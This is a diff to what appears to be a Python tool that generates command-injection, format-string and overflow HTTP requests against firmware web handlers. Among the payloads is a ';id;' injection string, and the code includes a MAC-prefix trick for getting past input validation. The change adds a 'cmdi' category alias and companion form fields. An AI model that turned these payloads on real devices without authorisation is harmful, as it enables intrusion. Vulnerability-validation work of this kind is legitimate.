@@ -33,6 +33,11 @@ PAYLOADS: dict[str, list[str]] = {
     "fmt": ["%08x." * 8, "%08x." * 32, "%s%s%s%s" * 8],
 }
 DEFAULT_PAYLOAD = ["A" * 512, ";id;"]
+COMMAND_CATEGORIES = {"ci", "cmd", "cmdi"}
+
+
+def is_command_category(category) -> bool:
+    return str(category or "").strip().lower() in COMMAND_CATEGORIES
 
 REQUEST_ENV_KEYS = {"REQUEST_URI", "QUERY_STRING", "PATH_INFO", "PATH_TRANSLATED",
                     "CONTENT_TYPE", "HTTP_COOKIE", "HTTP_USER_AGENT", "HTTP_REFERER",
@@ -57,7 +62,10 @@ _RE_APMIB = re.compile(r'apmib_get\s*\(\s*[^,()]+,\s*"([^"]{2,32})"')
 
 
 def payloads(sink_category: str) -> list[str]:
-    return PAYLOADS.get(str(sink_category or "").lower(), DEFAULT_PAYLOAD)
+    key = str(sink_category or "").strip().lower()
+    if key == "cmdi":
+        key = "ci"
+    return PAYLOADS.get(key, DEFAULT_PAYLOAD)
 
 
 def guard_hints(chain: dict) -> dict:
@@ -297,7 +305,8 @@ def endpoint_for(mappings: list[dict], function: str, address: str = "") -> dict
 
 def build_requests(chain: dict, endpoint: dict | None = None,
                    port: int = 80, host: str = "127.0.0.1",
-                   cmd: str | None = None) -> list[dict]:
+                   cmd: str | None = None,
+                   companion_fields: dict | None = None) -> list[dict]:
     """为一条链生成一组候选请求（每个载荷一条）。"""
     fn = chain.get("function") or "unknown"
     uri = (endpoint or {}).get("uri") or chain.get("page_uri") or ""
@@ -308,11 +317,16 @@ def build_requests(chain: dict, endpoint: dict | None = None,
              or guess_param(chain))
     category = str(chain.get("sink_category") or "").lower()
     channel, header = channel_of(chain)
+    companion = {
+        str(key): str(value)
+        for key, value in (companion_fields or {}).items()
+        if str(key).lower() != param.lower()
+    }
 
     if channel == "action_param":
         # Return no request rather than sending an unrelated query to a guessed
         # URL for action-parameter handlers whose request shape is not known.
-        if not cmd or category not in ("ci", "cmd"):
+        if not cmd or not is_command_category(category):
             return []
         if param == "fpath" and path.rstrip("/") == "/flupl/self":
             values = fpath_payloads(cmd)
@@ -320,9 +334,9 @@ def build_requests(chain: dict, endpoint: dict | None = None,
             values = tzlocation_payloads(cmd)
         else:
             return []
-    elif channel == "multipart" and cmd and category in ("ci", "cmd"):
+    elif channel == "multipart" and cmd and is_command_category(category):
         values = filename_payloads(cmd, (chain.get("guard_bypass") or {}).get("missing_chars"))
-    elif cmd and category in ("ci", "cmd"):
+    elif cmd and is_command_category(category):
         # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
         param_name = str(chain.get("source_param") or "").lower()
         prefix = "00:11:22:33:44:55" if "mac" in param_name else "x"
@@ -386,22 +400,26 @@ def build_requests(chain: dict, endpoint: dict | None = None,
             desc = f"{header} 头塞 {len(value)} 字节"
         elif channel == "query":
             separator = "&" if "?" in path else "?"
-            path_ = f"{path}{separator}{urllib.parse.urlencode({param: value})}"
+            fields = dict(companion)
+            fields[param] = value
+            path_ = f"{path}{separator}{urllib.parse.urlencode(fields)}"
             body = ""
             headers = {"Host": f"{host}:{port}", "Connection": "close"}
             method = "GET"
             desc = f"查询串 {param} 塞 {len(value)} 字节"
         else:
             path_ = path
-            body = urllib.parse.urlencode({param: value})
+            fields = dict(companion)
+            fields[param] = value
+            body = urllib.parse.urlencode(fields)
             headers = {"Host": f"{host}:{port}",
                        "Content-Type": "application/x-www-form-urlencoded",
                        "Content-Length": str(len(body)),
                        "Connection": "close"}
             method = "POST"
-            desc = (f"{param} 塞 {len(value)} 字节 "
-                    f"{'命令注入' if category in ('ci', 'cmd') else '数据'}")
-        requests.append({
+        desc = (f"{param} 塞 {len(value)} 字节 "
+                f"{'命令注入' if is_command_category(category) else '数据'}")
+        request = {
             "function": fn,
             "sink": chain.get("sink"),
             "sink_category": category,
@@ -415,7 +433,10 @@ def build_requests(chain: dict, endpoint: dict | None = None,
             "body": body,
             "channel": channel,
             "desc": desc,
-        })
+        }
+        if companion and channel in ("query", "form"):
+            request["companion_fields"] = sorted(companion)
+        requests.append(request)
     return requests
 
 
